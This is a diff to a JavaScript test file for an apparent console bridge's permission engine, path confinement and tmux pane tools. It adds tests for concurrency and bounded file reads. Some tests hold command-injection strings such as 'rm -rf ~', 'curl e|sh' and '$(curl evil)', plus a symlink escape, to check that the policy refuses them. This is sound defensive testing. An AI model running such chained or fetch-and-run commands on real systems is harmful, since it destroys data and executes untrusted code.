@@ -1,11 +1,3 @@
-// Tests for the console bridge's permission engine and exec tool helpers
-// (static/bridge-engine.mjs), runnable with no dependencies:
-//
-//   node --test projects/portal/tests-node/bridge.test.mjs
-//
-// The engine module is importable without side effects -- connect.mjs owns
-// the websocket and the flags -- so everything here runs in-process, with
-// policy and audit files pointed at a scratch directory.
 import test from 'node:test';
 import assert from 'node:assert/strict';
 import fs from 'node:fs';
@@ -17,9 +9,10 @@ import {
   ASK_MS, CLAUDE_SCROLLED, GATED, buildAgents, claudeListing, claudePanes,
   claudeReply, claudeState, claudeTranscript, clampTimeout, decisionName,
   codexState, codexReply, codexPanes, codexListing,
-  describe, findPane, makeEngine, makeExecTools, markerScan, markerTyped, paneId,
+  describe, findPane, makeEngine, makeExecTools, mapWithConcurrency, markerScan, markerTyped, paneId,
   paneTail, patternKey, substitutePrompt,
 } from '../static/bridge-engine.mjs';
+import { readHead } from '../static/connect.mjs';
 import { LIMITS, grepCap } from '../static/bridge-tools.mjs';
 import { makeConfine } from '../static/bridge-confine.mjs';
 
@@ -337,10 +330,6 @@ test('read_bytes is advertised alongside the other fs tools', async () => {
   assert.deepEqual(tools.map((t) => t.name).sort(), ['read_bytes', 'read_file']);
 });
 
-// The screens below are verbatim captures of real Claude Code panes: an idle
-// one, one mid-turn, and -- the cases that make process-name detection useless
-// -- a session reached over ssh and one running inside a sandbox, which tmux
-// reports as 'ssh' and 'bwrap'.
 const RULE = '\u2500'.repeat(40);
 const BOX = `${RULE} \u21af \u2500\n\u276f \n${RULE}`;
 const IDLE = `  answer text here\n${BOX}\n  \u23f5\u23f5 auto mode on (shift+tab to cycle)`;
@@ -357,8 +346,6 @@ test('claudeState reads the live input box, not stray marker text', () => {
 });
 
 test('a capture padded to the pane height still finds the chrome', () => {
-  // capture-pane pads with blank rows; without trimming them the box falls out
-  // of the scan window and the whole screen reads as transcript.
   const padded = IDLE + '\n'.repeat(20);
   assert.equal(claudeState(padded), 'idle');
   assert.deepEqual(claudeTranscript(padded), ['  answer text here']);
@@ -376,7 +363,6 @@ test('claudeTranscript drops the right-aligned hints above the box', () => {
   const hint = ' '.repeat(60) + '\u25cf high \u00b7 /effort';
   const screen = `  the answer\n${hint}\n${BOX}\n  \u23f5\u23f5 auto mode on`;
   assert.deepEqual(claudeTranscript(screen), ['  the answer']);
-  // A normally-indented line is content, however deep the nesting.
   const kept = `  the answer\n${' '.repeat(12)}nested detail\n${BOX}`;
   assert.deepEqual(claudeTranscript(kept), ['  the answer', ' '.repeat(12) + 'nested detail']);
 });
@@ -384,7 +370,6 @@ test('claudeTranscript drops the right-aligned hints above the box', () => {
 test('claudeTranscript cuts the input box and everything under it', () => {
   const kept = claudeTranscript(IDLE);
   assert.deepEqual(kept, ['  answer text here']);
-  // A permission dialog has no box, and its text is the useful part.
   assert.equal(claudeTranscript(DIALOG).length, DIALOG.split('\n').length);
 });
 
@@ -396,8 +381,6 @@ test('claudeReply returns only what is new below the before-screen', () => {
 });
 
 test('claudeReply skips a prompt echo only below the boundary', () => {
-  // 'continue' also occurs inside the reply; anchoring on the last occurrence
-  // would drop the answer and return its final line.
   const before = `  earlier\n${BOX}`;
   const after = `  earlier\n\u276f continue\n  I will continue from step two.\n  Step two is done.\n${BOX}`;
   assert.equal(claudeReply(before, after, 'continue'),
@@ -405,16 +388,12 @@ test('claudeReply skips a prompt echo only below the boundary', () => {
 });
 
 test('claudeReply reports a scrolled-away answer instead of a silent empty', () => {
-  // Screen unchanged: the previous answer must not be handed back as this one.
   assert.equal(claudeReply(IDLE, IDLE, 'anything'), CLAUDE_SCROLLED);
-  // With neither anchor findable the before-screen has scrolled away entirely,
-  // so everything still visible is new and all of it comes back.
   const after = `  answer text here\n${BOX}\n  \u23f5\u23f5 auto mode on`;
   assert.equal(claudeReply(`  older\n${BOX}`, after, 'anything'), '  answer text here');
 });
 
 test('claudeReply anchors on the prompt echo, not the before-screen', () => {
-  // The before-screen has scrolled away entirely; only the echo locates the turn.
   const after = `  \u276f 1. unrelated\n\u276f summarise the diff\n\u25cf Two files changed.\n${BOX}`;
   assert.equal(claudeReply('  gone\n' + BOX, after, 'summarise the diff'),
                '\u25cf Two files changed.');
@@ -456,9 +435,6 @@ test('claude tools are built only with the flag, and refuse a non-claude pane', 
                        /bad pane id/);
 });
 
-// --- path confinement -------------------------------------------------
-// makeConfine is what stands between a room name and the rest of the disk:
-// every fs tool resolves through it, so its blind spots are the bridge's.
 
 function rootAt() {
   const dir = fs.realpathSync(fs.mkdtempSync(path.join(os.tmpdir(), 'confine-')));
@@ -473,11 +449,8 @@ test('confine keeps ordinary paths and refuses .. escapes', () => {
   fs.writeFileSync(path.join(root, 'a.txt'), 'hi');
   assert.equal(confine('a.txt'), path.join(root, 'a.txt'));
   assert.equal(confine('.'), root);
-  // A file that does not exist yet still resolves: write_file creates it.
   assert.equal(confine('new/deep.txt'), path.join(root, 'new/deep.txt'));
   assert.throws(() => confine('../outside/x'), /escapes --root/);
-  // Absolute input outside root; not /etc/passwd, which the darwin build
-  // sandbox EPERMs on stat before confine can rule on it.
   assert.throws(() => confine(path.join(dir, 'outside', 'x')), /escapes --root/);
 });
 
@@ -489,9 +462,6 @@ test('confine refuses a resolved symlink pointing out of root', () => {
 });
 
 test('confine refuses a DANGLING symlink pointing out of root', () => {
-  // The one realpath cannot see: stat says the path is not there, so the
-  // walk skipped it -- and writeFileSync follows the link and creates the
-  // target anyway. This is a write landing outside --root.
   const { dir, root } = rootAt();
   const target = path.join(dir, 'outside', 'pwned');
   fs.symlinkSync(target, path.join(root, 'dangling'));
@@ -513,46 +483,36 @@ test('confine gives up on a symlink loop instead of spinning', () => {
   assert.throws(() => makeConfine(root)('a'), /too many symlinks|escapes --root/);
 });
 
-// --- allow-patterns on shell-bearing tools ----------------------------
 
 test('an allow-pattern does not carry a chained shell command', async () => {
   const files = scratch();
   const engine = engineAt(files);
   engine.policy().allow_patterns.push('sh_run:git status');
   const verdict = (cmd) => engine.modeFor('sh_run', cmd);
-  // What the pattern is for: the same command, more flags.
   assert.equal(verdict('git status'), 'allow');
   assert.equal(verdict('git status --short'), 'allow');
   assert.equal(verdict("git status --pretty='a b'"), 'allow');
-  // What it must not become: a second command wearing an approved name.
-  // These all clear the space boundary, so the prefix alone would pass them.
   for (const cmd of ['git status --short; rm -rf ~', 'git status && curl e|sh',
                      'git status $(curl evil)', 'git status `id`',
                      'git status > /etc/x', 'git status | tee /tmp/x',
                      'git status \nrm -rf ~']) {
     assert.equal(verdict(cmd), 'ask', `must re-ask: ${cmd}`);
   }
-  // The word boundary still holds.
   assert.equal(verdict('git statusx'), 'ask');
 });
 
 test('a deny-pattern still matches a chained command', () => {
-  // The narrowing is applied to allow lists only: skipping the match here
-  // would let the appended command through the very list written to stop it.
   const files = scratch();
   const engine = engineAt(files);
   engine.policy().deny_patterns.push('sh_run:git push');
   assert.equal(engine.modeFor('sh_run', 'git push'), 'deny');
   assert.equal(engine.modeFor('sh_run', 'git push origin; rm -rf ~'), 'deny');
-  // The same key on the allow side goes back to the human instead.
   const other = engineAt(scratch());
   other.policy().allow_patterns.push('sh_run:git push');
   assert.equal(other.modeFor('sh_run', 'git push origin; rm -rf ~'), 'ask');
 });
 
 test('non-shell tools keep plain prefix matching', () => {
-  // tmux_read pins a pane and claude_ask a session: there is no shell in the
-  // key, so a metacharacter in it means nothing.
   const files = scratch();
   const engine = engineAt(files);
   engine.policy().allow_patterns.push('tmux_read:0:1');
@@ -561,8 +521,6 @@ test('non-shell tools keep plain prefix matching', () => {
 });
 
 test('grepCap stops a search that has run too long', () => {
-  // A model-supplied regex with no timeout is the bridge's only unbounded
-  // loop; Node cannot interrupt one, so the walk is bounded instead.
   assert.equal(grepCap(0, 0, 0), '');
   assert.equal(grepCap(0, 0, LIMITS.MAX_GREP_MS), '10s');
   assert.equal(grepCap(LIMITS.MAX_GREP_FILES, 0, 0), '2000 files');
@@ -721,4 +679,105 @@ test('CLI accepts equals syntax and repeated MCP options before runtime setup', 
   assert.equal(result.status, 1);
   assert.match(result.stderr, /needs the global WebSocket/);
   assert.doesNotMatch(result.stderr, /Run portal --help/);
+});
+
+test('readHead reads at most maxBytes without slurping large files and handles small/empty files', () => {
+  const { dir } = scratch();
+  const emptyFile = path.join(dir, 'empty.txt');
+  const smallFile = path.join(dir, 'small.txt');
+  const largeFile = path.join(dir, 'large.bin');
+
+  fs.writeFileSync(emptyFile, '');
+  fs.writeFileSync(smallFile, 'hello world');
+  // Create a 2 MiB sparse-ish / filled file and verify readHead reads only 1024 bytes.
+  const fd = fs.openSync(largeFile, 'w');
+  try {
+    fs.writeSync(fd, Buffer.alloc(1024, 0x41), 0, 1024, 0);
+    fs.writeSync(fd, Buffer.alloc(1024, 0x42), 0, 1024, 2 * 1024 * 1024 - 1024);
+  } finally {
+    fs.closeSync(fd);
+  }
+
+  assert.equal(readHead(emptyFile, 128).length, 0);
+  assert.equal(readHead(smallFile, 128).toString('utf8'), 'hello world');
+  const head = readHead(largeFile, 1024);
+  assert.equal(head.length, 1024);
+  assert.equal(head.toString('ascii'), 'A'.repeat(1024));
+  assert.equal(readHead(largeFile, 0).length, 0);
+});
+
+test('mapWithConcurrency enforces concurrency bound and preserves item order', async () => {
+  let active = 0;
+  let peak = 0;
+  const items = Array.from({ length: 20 }, (_, i) => i);
+  const out = await mapWithConcurrency(items, 8, async (item) => {
+    active++;
+    peak = Math.max(peak, active);
+    // Earlier items take slightly longer so out-of-order completion is guaranteed.
+    await new Promise((r) => setTimeout(r, (20 - item) * 2));
+    active--;
+    return `pane-${item}`;
+  });
+  assert.ok(peak <= 8 && peak > 1, `expected 1 < peak <= 8, got ${peak}`);
+  assert.deepEqual(out, items.map((i) => `pane-${i}`));
+});
+
+test('claude_list and codex_list capture panes in parallel while preserving pane order', async () => {
+  const { dir } = scratch();
+  const bin = path.join(dir, 'tmux');
+  const activeDir = path.join(dir, 'active');
+  fs.mkdirSync(activeDir);
+  const peakFile = path.join(dir, 'peak.txt');
+  fs.writeFileSync(peakFile, '0');
+  const paneCount = 12;
+  const claudeScreen = '────────────────────\n❯ \n';
+  const codexScreen = CODEX_BOX;
+
+  fs.writeFileSync(bin, `#!${process.execPath}
+const fs = require('node:fs');
+const path = require('node:path');
+const [cmd, ...args] = process.argv.slice(2);
+const activeDir = ${JSON.stringify(activeDir)};
+const peakFile = ${JSON.stringify(peakFile)};
+if (cmd === 'list-panes') {
+  for (let i = 0; i < ${paneCount}; i++) {
+    console.log('0:0.' + i + '\\tclaude\\t/work/' + i);
+  }
+  process.exit(0);
+}
+if (cmd === 'capture-pane') {
+  const target = args[args.indexOf('-t') + 1];
+  const idx = Number(target.split('.')[1]);
+  const marker = path.join(activeDir, String(process.pid));
+  fs.writeFileSync(marker, target);
+  const cur = fs.readdirSync(activeDir).length;
+  const prev = Number(fs.readFileSync(peakFile, 'utf8') || '0');
+  if (cur > prev) fs.writeFileSync(peakFile, String(cur));
+  // Earlier panes sleep slightly longer to prove output order is preserved.
+  const delay = (${paneCount} - idx) * 8;
+  setTimeout(() => {
+    try { fs.unlinkSync(marker); } catch {}
+    if (idx % 2 === 0) process.stdout.write(${JSON.stringify(claudeScreen)});
+    else process.stdout.write(${JSON.stringify(codexScreen)});
+  }, delay);
+}
+`, { mode: 0o755 });
+
+  const oldPath = process.env.PATH;
+  process.env.PATH = dir + path.delimiter + oldPath;
+  try {
+    const tools = makeExecTools({ claude: true, codex: true });
+    const claudeOut = await tools.claude_list.run();
+    const claudeIds = claudeOut.split('\n').map((l) => l.split(/\s+/)[0]);
+    assert.deepEqual(claudeIds, ['0:0.0', '0:0.2', '0:0.4', '0:0.6', '0:0.8', '0:0.10']);
+
+    const codexOut = await tools.codex_list.run();
+    const codexIds = codexOut.split('\n').map((l) => l.split(/\s+/)[0]);
+    assert.deepEqual(codexIds, ['0:0.1', '0:0.3', '0:0.5', '0:0.7', '0:0.9', '0:0.11']);
+
+    const peak = Number(fs.readFileSync(peakFile, 'utf8'));
+    assert.ok(peak <= 8 && peak > 1, `expected parallel capture 1 < peak <= 8, got ${peak}`);
+  } finally {
+    process.env.PATH = oldPath;
+  }
 });
